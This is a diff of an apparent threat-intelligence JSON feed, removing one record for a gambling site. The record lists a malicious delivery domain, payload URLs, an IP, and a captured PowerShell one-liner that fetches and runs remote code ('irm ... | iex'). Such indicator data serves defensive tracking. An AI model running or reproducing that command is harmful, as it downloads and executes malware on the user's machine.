@@ -12426,29 +12426,5 @@
     ],
     "ReportId": "cmx5vuu4s0a6b0omlxnwfx5v0",
     "ScannedAt": "2026-12-02T08:47:44.705000+00:00"
-  },
-  {
-    "UrlDomain": "situsjudibolaresmis.com",
-    "DeliveryUrl": [
-      "browse-gh-codes.beer"
-    ],
-    "PayloadUrl": [
-      "https://browse-gh-codes.beer/812acd0fcc689972"
-    ],
-    "IP": [
-      "188.114.96.0"
-    ],
-    "Related": [
-      {
-        "Value": "https://browse-gh-codes.beer/api.php?s=6d61d3c4f0ecf193c89fbb37ccc86999b416c0289e00584d&amp;_v=29936482",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'browse-gh-codes.beer/812acd0fcc689972'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browse-gh-codes.beer/812acd0fcc689972"
-    ],
-    "ReportId": "cmx5olom209ym0oml58cxaomx",
-    "ScannedAt": "2026-12-02T05:24:40.356000+00:00"
   }
 ]
